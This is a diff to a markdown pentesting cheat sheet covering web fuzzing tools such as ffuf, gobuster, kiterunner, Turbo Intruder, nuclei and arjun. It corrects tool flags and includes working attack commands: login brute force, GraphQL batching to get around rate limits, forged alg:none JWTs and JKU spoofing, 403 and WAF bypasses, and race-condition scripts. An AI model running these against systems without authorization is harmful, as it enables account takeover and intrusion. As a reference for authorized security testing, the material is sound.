@@ -52,11 +52,11 @@ ffuf -u https://target.com/FUZZ -w /path/to/wordlist.txt
 | `-d` | POST body data |
 | `-H` | Header (`-H "Cookie: session=abc"`) |
 | `-b` | Cookie string |
-| `-e` | Extensions to append (`,php,.html,.txt`) |
+| `-e` | Extensions to append, comma-separated with dots (`.php,.html,.txt`) — extends the `FUZZ` keyword only |
 | `-t` | Threads (default 40) |
 | `-rate` | Max requests/sec |
 | `-timeout` | Per-request timeout (seconds) |
-| `-recursion` | Recursive fuzzing on found dirs |
+| `-recursion` | Recursive fuzzing on found dirs — only works when the URL **ends in** `FUZZ` |
 | `-recursion-depth` | Max recursion depth |
 | `-ic` | Ignore comments in wordlist |
 | `-c` | Colorize output |
@@ -96,7 +96,7 @@ ffuf -request reqfile.txt -request-proto https -w wordlist.txt -mc 200
 
 So an authenticated JSON-API fuzz becomes: paste the request that already works, replace the one value with `FUZZ`, run — no rebuilding auth by hand. This is also the cleanest way to fuzz a value **deep inside** a body or a signed/cookied request.
 
-> [!tip] Generating candidates instead of reading a file? `--input-cmd` streams an external generator's stdout as the wordlist: `ffuf -u http://t/FUZZ --input-cmd 'seq 1 5000'` (numeric IDs / IDOR sweeps), or pipe `crunch`/a script — no wordlist on disk. Pairs with `-request` to fuzz a generated value inside a captured request.
+> [!tip] **Generated payloads.** For a plain range, use process substitution: `ffuf -u http://t/api/user/FUZZ -w <(seq 1 5000)`. `-input-cmd` is different: ffuf runs the command **once per payload**, exposes the counter as `$FFUF_NUM`, and **requires `-input-num`**. Use `printf`, not `echo`, because a trailing newline breaks a URL payload (verified: `echo` → 0 valid requests, `printf` → all valid): `ffuf -u 'http://t/id=FUZZ' -input-cmd 'printf %s $FFUF_NUM' -input-num 5000`. It's built for per-request generators like `radamsa --seed $FFUF_NUM`.
 
 ---
 
@@ -106,8 +106,8 @@ So an authenticated JSON-API fuzz becomes: paste the request that already works,
 # Basic
 ffuf -u http://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt
 
-# Filter 404 noise by size
-ffuf -u http://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -fs 0
+# Filter 404 noise by size — use the size of a known-miss response (-fs 0 only drops empty bodies)
+ffuf -u http://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -fs <404_size>
 
 # Match only interesting codes
 ffuf -u http://target.com/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -mc 200,301,302,403
@@ -231,7 +231,7 @@ Send the same parameter multiple times — different frameworks handle duplicate
 ```bash
 # HTTP Parameter Pollution (HPP) basics
 # PHP: last value wins    → ?id=1&id=2  → id=2
-# ASP.NET: first value wins → ?id=1&id=2  → id=1
+# ASP.NET: values JOINED  → ?id=1&id=2  → id="1,2"   (Request.QueryString["id"])
 # Node.js: array           → ?id=1&id=2  → id=['1','2']
 # Flask: first value wins
 
@@ -300,7 +300,7 @@ ffuf -u http://target.com/profile -b "session=FUZZ" -w sessions.txt -mc 200 -fs 
 | `Discovery/Web-Content/raft-medium-directories.txt` | Directory brute force |
 | `Discovery/Web-Content/raft-medium-files.txt` | File brute force |
 | `Discovery/Web-Content/raft-medium-words-lowercase.txt` | Generic words + extensions |
-| `Discovery/Web-Content/directory-list-2.3-medium.txt` | Dirbuster-style dirs |
+| `Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt` | Dirbuster-style dirs (renamed in current SecLists — the old `directory-list-2.3-medium.txt` path is gone) |
 | `Discovery/Web-Content/burp-parameter-names.txt` | GET/POST param names |
 | `Discovery/Web-Content/api/api-endpoints.txt` | API endpoint names |
 | `Discovery/DNS/subdomains-top1million-5000.txt` | Subdomain/vhost fuzzing |
@@ -340,8 +340,10 @@ katana -u https://target.com -headless -jc \
   -fs fqdn -o endpoints.txt
 
 # Feed the results straight into a parameter or vuln pass
-katana -u https://target.com -jc -silent | httpx -silent -mc 200 | tee live.txt
+katana -u https://target.com -jc -silent | httpx-toolkit -silent -mc 200 | tee live.txt
 ```
+
+> [!warning] **On Kali, `httpx` is the wrong program.** `/usr/bin/httpx` is the *Python* httpx HTTP client (`httpx -h` errors with "Option '-h' requires 2 arguments"). ProjectDiscovery's prober is packaged as **`httpx-toolkit`** (verified on this Kali). Every `… | httpx -silent` pipeline needs `httpx-toolkit` there, or a `go install`ed binary that comes earlier in `$PATH`.
 
 | Flag | Description |
 |---|---|
@@ -420,6 +422,7 @@ gobuster dir -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/r
 | `-r` | Follow redirects |
 | `-e` | Print full URLs in output |
 | `-q` | Quiet — no banner |
+| `-d` | **Delay** in gobuster 3.8 (`--delay`) — NOT the DNS domain any more |
 | `-o` | Output file |
 | `--timeout` | Request timeout |
 | `--delay` | Delay between requests (rate limiting) |
@@ -427,14 +430,15 @@ gobuster dir -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/r
 ### dns — Subdomain Enumeration
 
 ```bash
-# Basic subdomain brute force
-gobuster dns -d target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t 50
+# gobuster 3.8: the domain flag is --do / --domain (-d now means --delay — verified with -h)
+gobuster dns --do target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t 50
 
-# Show IP addresses of discovered subdomains
-gobuster dns -d target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 50 --show-ips
+# Also check CNAMEs (dangling CNAMEs = takeover candidates)
+gobuster dns --do target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt -t 50 -c
 
-# Use specific DNS resolver
-gobuster dns -d target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r 8.8.8.8 -t 50
+# Use a specific resolver (no short flag) — and --wc to push on past a wildcard record
+gobuster dns --do target.com -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt --resolver 8.8.8.8 -t 50
+# (older 3.x builds used -d for the domain, -r for the resolver and had --show-ips; 3.8 dropped them)
 ```
 
 ### vhost — Virtual Host Enumeration
@@ -508,8 +512,11 @@ kr scan http://target.com -w routes-large.kite -H "Authorization: Bearer <token>
 # Scan multiple targets
 kr scan targets.txt -w routes-large.kite
 
-# Output to file
-kr scan http://target.com -w routes-large.kite -o results.txt
+# Output — -o sets the FORMAT (pretty|text|json), not a file. Redirect to save:
+kr scan http://target.com -w routes-large.kite -o json > results.json
+
+# Or use a named Assetnote list without downloading it first (-A)
+kr scan http://target.com -A=apiroutes-210328:20000
 ```
 
 ### Key Flags
@@ -517,23 +524,26 @@ kr scan http://target.com -w routes-large.kite -o results.txt
 | Flag | Description |
 |---|---|
 | `-w` | Wordlist (`.kite` or `.txt`) |
-| `-x` | Concurrent requests (default 10) |
+| `-x` | Max connections per host |
 | `-H` | Custom header (repeatable) |
-| `-A` | User-agent string |
+| `-A` | **Assetnote wordlist** by name (`-A=apiroutes-210328:20000`) — not a user agent |
+| `-u` | User-agent string |
 | `--kitebuilder-full-scan` | Try all HTTP methods per route |
-| `--fail-status-codes` | Codes to treat as failure (default: 400,401,404,403,501,502,426,411) |
-| `--ignore-length` | Filter by response length |
-| `--delay` | Delay between requests (ms) |
-| `-o` | Output file |
-| `--json` | JSON output |
+| `--fail-status-codes` / `--success-status-codes` | Status codes to drop / keep |
+| `--ignore-length` (`-l`) | Ignore responses of these lengths |
+| `-d` / `--delay` | Delay between requests |
+| `-o` | Output **format**: `pretty` (default), `text`, `json` |
+
+Flags verified against `cmd/kiterunner/cmd/scan.go` + `root.go`.
 
 ### Replay in Burp
 
 Found an interesting endpoint? Replay it through Burp for manual inspection:
 
 ```bash
-# Route all kr traffic through Burp proxy
-kr scan http://target.com -w routes-large.kite --proxy http://127.0.0.1:8080
+# `kr scan` has NO proxy flag. Replay a single hit through Burp with kitebuilder replay —
+# paste the result line kr printed:
+kr kb replay -w routes-large.kite -p http://127.0.0.1:8080 "GET 403 [ 287, 13, 1] http://target.com/api/v1/admin 0cc39f76702ea287ec3e93f4b4710db9c8a86251"
 ```
 
 ### Brute API with Text Wordlist
@@ -569,8 +579,9 @@ wfuzz -c -w /usr/share/wordlists/rockyou.txt --hc 401 -d "username=admin&passwor
 # Header fuzzing
 wfuzz -c -w agents.txt -H "User-Agent: FUZZ" --hc 403 http://target.com/admin
 
-# Multiple positions (pitchfork)
-wfuzz -c -z file,users.txt -z file,passwords.txt --hc 401 -d "user=FUZZ&pass=FUZ2Z" http://target.com/login
+# Multiple positions — default iterator is "product" (every combination);
+# -m zip pairs line N with line N (pitchfork)
+wfuzz -c -z file,users.txt -z file,passwords.txt -m zip --hc 401 -d "user=FUZZ&pass=FUZ2Z" http://target.com/login
 ```
 
 **wfuzz filter flags:**
@@ -622,11 +633,13 @@ Turbo Intruder ships with ready-made scripts — select from the dropdown:
 
 | Script | Use Case |
 |---|---|
-| `examples/basic.py` | Standard wordlist fuzzing |
-| `examples/multipleParameters.py` | Fuzz multiple positions |
-| `examples/sprayAndPray.py` | Password spraying |
-| `examples/raceCondition.py` | Single-packet race condition attack |
-| `examples/raceConditionFullSpeed.py` | Max-speed race condition |
+| `basic.py` | Standard wordlist fuzzing |
+| `multipleParameters.py` | Fuzz multiple positions |
+| `race-single-packet-attack.py` | Single-packet race condition (HTTP/2) |
+| `race-multi-endpoint.py` | Race across several different endpoints |
+| `ratelimit.py` / `timing.py` | Rate-limit and timing-attack helpers |
+
+(Names from the repo's `resources/examples/` folder. There is no `sprayAndPray.py`/`raceCondition.py`.)
 
 ### Standard Wordlist Fuzzing
 
@@ -645,7 +658,7 @@ def handleResponse(req, interesting):
         table.add(req)
 ```
 
-### Password Spraying
+### Login Brute Force (one user, many passwords)
 
 ```python
 def queueRequests(target, wordlists):
@@ -658,7 +671,7 @@ def queueRequests(target, wordlists):
         engine.queue(target.req, word.rstrip())
 
 def handleResponse(req, interesting):
-    if '302' in req.status or 'Invalid' not in req.response:
+    if req.status == 302 or 'Invalid' not in req.response:   # req.status is an int
         table.add(req)
 ```
 
@@ -670,14 +683,13 @@ Sends all requests in a **single TCP packet** so the server processes them simul
 def queueRequests(target, wordlists):
     engine = RequestEngine(endpoint=target.endpoint,
                            concurrentConnections=1,
-                           requestsPerConnection=100,
-                           pipeline=False)
+                           engine=Engine.BURP2)        # single-packet attack needs BURP2
 
-    # Queue N identical requests — all arrive at the same time
+    # Queue N identical requests BEHIND a gate — without gate=... openGate() releases nothing
     for i in range(20):
-        engine.queue(target.req)
+        engine.queue(target.req, gate='race1')
 
-    # Gate releases all queued requests simultaneously
+    # Release them together (the last bytes of every request go in one packet)
     engine.openGate('race1')
 
 def handleResponse(req, interesting):
@@ -693,13 +705,14 @@ def handleResponse(req, interesting):
 | `concurrentConnections` | Parallel TCP connections |
 | `requestsPerConnection` | Requests per connection (pipelining) |
 | `pipeline` | HTTP/1.1 pipelining — faster but less compatible |
-| `engine=Engine.HTTP2` | Use HTTP/2 (best for race conditions on H2 targets) |
+| `engine=Engine.BURP2` | Burp's HTTP/2 stack — what the single-packet race technique uses |
+| `engine=Engine.HTTP2` | Turbo's own HTTP/2 engine (high-throughput fuzzing) |
 
 ```python
-# HTTP/2 race condition (most reliable for modern targets)
+# HTTP/2 single-packet race condition (the race-single-packet-attack.py example)
 engine = RequestEngine(endpoint=target.endpoint,
                        concurrentConnections=1,
-                       engine=Engine.HTTP2)
+                       engine=Engine.BURP2)
 ```
 
 ### Filtering Results
@@ -751,8 +764,9 @@ feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/ra
 # HTTPS — ignore cert
 feroxbuster -u https://target.com -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -k
 
-# Save + resume (useful for long scans)
-feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt --output ferox_output.txt --resume-from ferox_output.txt
+# Save + resume — Ctrl+C writes a ferox-<timestamp>.state file; resume from THAT, not from --output
+feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -o ferox_output.txt
+feroxbuster --resume-from ferox-1606586780.state
 ```
 
 ### Key Flags
@@ -774,8 +788,9 @@ feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/ra
 | `-k` | Skip TLS verification |
 | `-m` | HTTP methods (`GET,POST`) |
 | `--auto-tune` | Auto-adjust concurrency |
-| `--output` | Output file (also used for resume) |
-| `--resume-from` | Resume a previous scan |
+| `-o` / `--output` | Output file (`--json` for JSON lines) |
+| `--resume-from` | Resume from the auto-saved `ferox-*.state` file |
+| `-D` / `--dont-filter` | Don't auto-filter wildcard responses |
 | `-q` | Quiet mode |
 
 ---
@@ -785,8 +800,8 @@ feroxbuster -u http://target.com -w /usr/share/seclists/Discovery/Web-Content/ra
 Finds undocumented GET/POST/JSON/XML parameters. Smarter than just fuzzing because it compares responses to detect when a param actually changes behaviour.
 
 ```bash
-# Install
-pip3 install arjun
+# Install — Kali blocks system pip (PEP 668)
+sudo apt install arjun        # or: pipx install arjun
 ```
 
 ### Basic Usage
@@ -824,7 +839,9 @@ arjun -u http://target.com/search -oJ results.json
 | `-u` | Target URL |
 | `-m` | Method: `GET`, `POST`, `JSON`, `XML` |
 | `-H` | Custom header |
-| `-d` | Add static POST data (`key=value`) |
+| `-d` | **Delay** between requests (seconds) |
+| `--include` | Static data sent with every request (e.g. a CSRF token or `api_key=...`) |
+| `-oB` | Replay found params through Burp (`127.0.0.1:8080`) |
 | `-w` | Custom wordlist |
 | `-t` | Threads |
 | `-c` | Chunks per request (default 500) |
@@ -873,15 +890,17 @@ A 403 means the resource exists but access is denied — worth probing further.
 
 ### Path Normalization / Encoding
 
+> [!warning] **curl normalises these before sending them.** Without `--path-as-is`, `/admin/.`, `/./admin/`, `/admin/./` all go out as `/admin/`, and even `/%2e%2e/admin` becomes `/admin` (verified against an echo server). The bypass never reaches the target. ffuf sends paths exactly as written.
+
 ```bash
 # Slash variations
-curl http://target.com/admin/
-curl http://target.com/admin/.
-curl http://target.com/admin//
-curl http://target.com/./admin/
-curl http://target.com/admin/./
-curl http://target.com/%2fadmin/
-curl http://target.com/admin%2f
+curl --path-as-is http://target.com/admin/
+curl --path-as-is http://target.com/admin/.
+curl --path-as-is http://target.com/admin//
+curl --path-as-is http://target.com/./admin/
+curl --path-as-is http://target.com/admin/./
+curl --path-as-is http://target.com/%2fadmin/
+curl --path-as-is http://target.com/admin%2f
 
 # Case variations
 curl http://target.com/Admin
@@ -889,8 +908,8 @@ curl http://target.com/ADMIN
 curl http://target.com/AdMiN
 
 # Unicode / double encode
-curl http://target.com/%61dmin          # %61 = 'a'
-curl http://target.com/%2e%2e/admin
+curl --path-as-is http://target.com/%61dmin          # %61 = 'a'
+curl --path-as-is http://target.com/%2e%2e/admin
 ```
 
 ### Method Switching
@@ -899,7 +918,7 @@ curl http://target.com/%2e%2e/admin
 curl -X POST http://target.com/admin
 curl -X PUT http://target.com/admin
 curl -X PATCH http://target.com/admin
-curl -X HEAD http://target.com/admin    # check if 200 vs 403
+curl -I http://target.com/admin         # HEAD — use -I; "-X HEAD" only renames the method and curl then waits for a body
 curl -X OPTIONS http://target.com/admin
 ```
 
@@ -987,7 +1006,7 @@ ffuf -u http://target.com/FUZZ -w graphql_endpoints.txt -X POST -H "Content-Type
 
 ```bash
 # Fuzz field names on a known type
-ffuf -u http://target.com/graphql -X POST -H "Content-Type: application/json" -d '{"query":"{ user { FUZZ } }"}' -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -fr "Cannot query field\|Unknown field"
+ffuf -u http://target.com/graphql -X POST -H "Content-Type: application/json" -d '{"query":"{ user { FUZZ } }"}' -w /usr/share/seclists/Discovery/Web-Content/burp-parameter-names.txt -fr 'Cannot query field|Unknown field'   # Go regex: plain | — "\|" matches a literal pipe and filters nothing (verified)
 
 # Fuzz argument values (e.g., IDOR via id)
 ffuf -u http://target.com/graphql -X POST -H "Content-Type: application/json" -d '{"query":"{ user(id: FUZZ) { id email } }"}' -w ids.txt -mc 200 -fr '"user":null'
@@ -995,7 +1014,13 @@ ffuf -u http://target.com/graphql -X POST -H "Content-Type: application/json" -d
 
 ### Batching Abuse (Rate Limit Bypass)
 
+Two forms: an **array** of operations (server must enable it; Apollo Server 4 has it off by default) and **aliases** in one operation (works on any server that doesn't cap query cost):
+
 ```bash
+# Alias batching — no server opt-in needed
+curl -s -X POST http://target.com/graphql -H "Content-Type: application/json" -d '{"query":"mutation { a: login(user:\"admin\", pass:\"password1\") { token } b: login(user:\"admin\", pass:\"password2\") { token } }"}'
+
+# Array batching
 # Send many queries in one request — bypasses per-request rate limiting
 curl -s -X POST http://target.com/graphql -H "Content-Type: application/json" -d '[
     {"query":"mutation { login(user:\"admin\", pass:\"password1\") { token } }"},
@@ -1014,10 +1039,10 @@ curl -s -X POST http://target.com/graphql -H "Content-Type: application/json" -d
 git clone https://github.com/dolevf/graphw00f && cd graphw00f
 python3 main.py -d -f -t http://target.com/graphql
 
-# clairvoyance — recover schema when introspection is disabled
-# (URL is positional, and it needs a wordlist)
-pip3 install clairvoyance
-clairvoyance -o schema.json -w /usr/share/wordlists/graphql.txt http://target.com/graphql
+# clairvoyance — recover schema when introspection is disabled (URL positional; built-in
+# wordlist by default, -w for your own FIELD-name list)
+pipx install clairvoyance
+clairvoyance http://target.com/graphql -o schema.json
 ```
 
 ---
@@ -1045,8 +1070,8 @@ done < found_dirs.txt
 # Step 1: subdomain brute
 subfinder -d target.com -silent | tee subdomains.txt
 
-# Step 2: probe live hosts
-cat subdomains.txt | httpx -silent -status-code -title | tee live_hosts.txt
+# Step 2: probe live hosts (httpx-toolkit on Kali — see the warning in Crawling)
+cat subdomains.txt | httpx-toolkit -silent -status-code -title | tee live_hosts.txt
 
 # Step 3: extract just the URLs
 cat live_hosts.txt | awk '{print $1}' > live_urls.txt
@@ -1064,8 +1089,8 @@ done < live_urls.txt
 # Step 1: find hidden params with arjun
 arjun -u http://target.com/search -oJ params.json
 
-# Step 2: extract param names
-cat params.json | jq -r '.[]' > param_names.txt
+# Step 2: extract param names — arjun's JSON is keyed by URL: {"<url>": {"method","headers","params":[...]}}
+jq -r '.[].params[]' params.json > param_names.txt
 
 # Step 3: fuzz each param for LFI/SSRF/SQLi
 while read param; do
@@ -1109,9 +1134,7 @@ cat timing.json | jq '.results | sort_by(.duration) | reverse | .[0:10] | .[] | 
 Simple, fast directory brute-forcer. Good for quick first-pass scans.
 
 ```bash
-# Install
-pip3 install dirsearch
-# or
+# Install (Kali blocks system pip)
 sudo apt install dirsearch
 
 # Basic
@@ -1159,9 +1182,12 @@ nikto -h http://target.com -id admin:password
 # Scan through Burp proxy
 nikto -h http://target.com -useproxy http://127.0.0.1:8080
 
-# Tune scan (select check categories)
-# -T 1 = Interesting files, 2 = Misconfigs, 3 = Info disclosure, 4 = Injection, 9 = SQL
-nikto -h http://target.com -T 1234
+# Tune scan (select check categories) — the option is -Tuning
+# 1 interesting files · 2 misconfig/default files · 3 info disclosure · 4 injection (XSS/HTML)
+# 5/7 remote file retrieval (web root / server-wide) · 6 DoS · 8 command exec · 9 SQLi
+# 0 file upload · a auth bypass · b software ID · c remote source inclusion · x = reverse (exclude)
+nikto -h http://target.com -Tuning 1234
+nikto -h http://target.com -Tuning x6     # everything EXCEPT denial-of-service checks
 
 # Multiple hosts from file
 nikto -h hosts.txt
@@ -1209,7 +1235,7 @@ nuclei -u http://target.com -severity critical,high
 nuclei -u http://target.com -severity medium,high,critical
 
 # Specific template
-nuclei -u http://target.com -t technologies/apache/apache-detect.yaml
+nuclei -u http://target.com -t http/technologies/apache/apache-detect.yaml   # templates now live under http/
 nuclei -u http://target.com -t http/exposures/
 
 # Exclude templates
@@ -1226,7 +1252,7 @@ nuclei -u http://target.com -o nuclei_results.txt
 nuclei -u http://target.com -jsonl -o nuclei_results.jsonl
 
 # Combine with subfinder/httpx pipeline
-subfinder -d target.com -silent | httpx -silent | nuclei -tags cve,misconfig -severity high,critical
+subfinder -d target.com -silent | httpx-toolkit -silent | nuclei -tags cve,misconfig -severity high,critical
 ```
 
 **Key template categories:**
@@ -1263,8 +1289,9 @@ Remove signature verification by setting algorithm to `none`:
 ```bash
 # Original header: {"alg":"HS256","typ":"JWT"}
 # Modified header: {"alg":"none","typ":"JWT"}
-echo -n '{"alg":"none","typ":"JWT"}' | base64 | tr -d '='    # encode new header
-echo -n '{"user":"admin","role":"admin"}' | base64 | tr -d '=' # encode new payload
+# base64URL: also swap + / for - _ (plain base64 output can contain them)
+echo -n '{"alg":"none","typ":"JWT"}' | base64 -w0 | tr '+/' '-_' | tr -d '='       # header
+echo -n '{"user":"admin","role":"admin"}' | base64 -w0 | tr '+/' '-_' | tr -d '='  # payload
 
 # Construct token: <new_header>.<new_payload>.   (empty signature, trailing dot)
 curl http://target.com/admin -H "Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyIjoiYWRtaW4ifQ."
@@ -1315,7 +1342,8 @@ git clone https://github.com/ticarpi/jwt_tool && cd jwt_tool   # not a PyPI pack
 python3 jwt_tool.py <token>             # decode and display
 jwt_tool <token> -T                     # tamper — interactive mode
 jwt_tool <token> -X a                   # alg:none attack
-jwt_tool <token> -X s                   # self-signed (inject own key)
+jwt_tool <token> -X i                   # inject an inline JWK (embed your own key in the header)
+jwt_tool <token> -X s -ju http://<you>/jwks.json   # spoof JWKS — point jku at a key set you host
 jwt_tool <token> -X k -pk pub.pem       # key confusion
 jwt_tool <token> -C -d wordlist.txt     # crack HMAC secret
 jwt_tool <token> -I -pc user -pv admin  # inject claim
@@ -1353,8 +1381,12 @@ ffuf -u "http://target.com/search?q=FUZZ" -w payloads.txt:FUZZ -enc FUZZ:urlenco
 ### Chunked Transfer Encoding
 
 ```bash
-# Bypass WAF body inspection by sending body in chunks
-curl http://target.com/login -H "Transfer-Encoding: chunked" -H "Content-Type: application/x-www-form-urlencoded" --data-binary $'5\r\nuser=\r\n5\r\nadmin\r\n0\r\n\r\n'
+# Split the body across chunk boundaries so a signature never appears in one piece.
+# Don't hand-chunk with curl: given "Transfer-Encoding: chunked", curl RE-CHUNKS your body,
+# so the server receives your chunk markers as literal data (verified against an echo server).
+# Send the raw request yourself instead:
+printf 'POST /login HTTP/1.1\r\nHost: target.com\r\nContent-Type: application/x-www-form-urlencoded\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n5\r\nuser=\r\n5\r\nadmin\r\n0\r\n\r\n' | nc target.com 80
+#   (HTTPS: pipe into  openssl s_client -connect target.com:443 -quiet ;  or edit the body in Burp Repeater)
 ```
 
 ### Case Mangling
@@ -1377,7 +1409,8 @@ curl http://target.com/login -H "Transfer-Encoding: chunked" -H "Content-Type: a
 curl http://target.com/ -H "X-Forwarded-For: 127.0.0.1" -H "X-Originating-IP: 127.0.0.1" -H "X-Remote-IP: 127.0.0.1" -H "X-Remote-Addr: 127.0.0.1"
 
 # Rotate User-Agent
-ffuf -u http://target.com/FUZZ -w wordlist.txt -H "User-Agent: UAFUZZ" -w /usr/share/seclists/Fuzzing/User-Agents/UserAgents.fuzz.txt:UAFUZZ -w wordlist.txt:FUZZ
+ffuf -u http://target.com/FUZZ -H "User-Agent: UAFUZZ" -w /usr/share/seclists/Fuzzing/User-Agents/UserAgents.fuzz.txt:UAFUZZ -w wordlist.txt:FUZZ -mode pitchfork
+#   pitchfork = one UA per path (clusterbomb would send every path with every UA)
 ```
 
 ### Null Bytes / Comment Injection
@@ -1527,20 +1560,20 @@ cat results.json | jq '.results[] | {url: .url, status: .status, length: .length
 | API-aware fuzzing | `kr scan http://target.com -w routes-large.kite` |
 | Crawl a JS-heavy SPA | `katana -u https://target.com -headless -jc -d 3` |
 | Extract endpoints from a JS bundle | `curl -s https://target.com/static/main.js \| grep -oE '"(/[a-zA-Z0-9_/.-]{3,})"'` |
-| Hidden parameter discovery | `arjun -u http://target.com/search -m GET` |
+| Hidden parameter discovery | `arjun -u http://target.com/search -m GET -oJ params.json` → `jq -r '.[].params[]' params.json` |
+| Probe live hosts (Kali) | `cat hosts.txt \| httpx-toolkit -silent -status-code -title` (`httpx` on Kali is the Python client) |
 | Template-based vuln scan | `nuclei -u http://target.com -tags cve,exposure,default-login -severity high,critical` |
 | First-pass web scan | `nikto -h http://target.com` |
-| 403 bypass probe | `curl http://target.com/admin -H "X-Forwarded-For: 127.0.0.1"` / try `/admin/.`, `/admin%2f`, `-X POST` |
+| 403 bypass probe | `curl http://target.com/admin -H "X-Forwarded-For: 127.0.0.1"` / `curl --path-as-is http://target.com/admin/.` (without `--path-as-is` curl strips it) |
 | GraphQL introspection | `curl -X POST http://target.com/graphql -d '{"query":"{ __schema { types { name } } }"}'` |
 | JWT alg:none | `jwt_tool <token> -X a` |
 | JWT secret crack | `hashcat -m 16500 jwt_token.txt rockyou.txt` |
-| Race condition (single packet) | Turbo Intruder `examples/raceConditionFullSpeed.py`, `concurrentConnections=1` |
+| Race condition (single packet) | Turbo Intruder `race-single-packet-attack.py` (`Engine.BURP2`, `gate=`), or Repeater *Send group in parallel* |
 | WebSocket manual fuzz | `wscat -c ws://target.com/ws -H "Authorization: Bearer <token>"` |
 | Route interesting hits through Burp only | `ffuf -u http://target.com/FUZZ -w wordlist.txt -mc 200,301,302,403 -replay-proxy http://127.0.0.1:8080` |
 
 ---
 
 *Created: 2026-03-02*
-*Updated: 2026-09-01*
-*Model: claude-opus-5*
-*Model: claude-opus-5*
+*Updated: 2026-10-11*
+*Model: claude-opus-5-5*
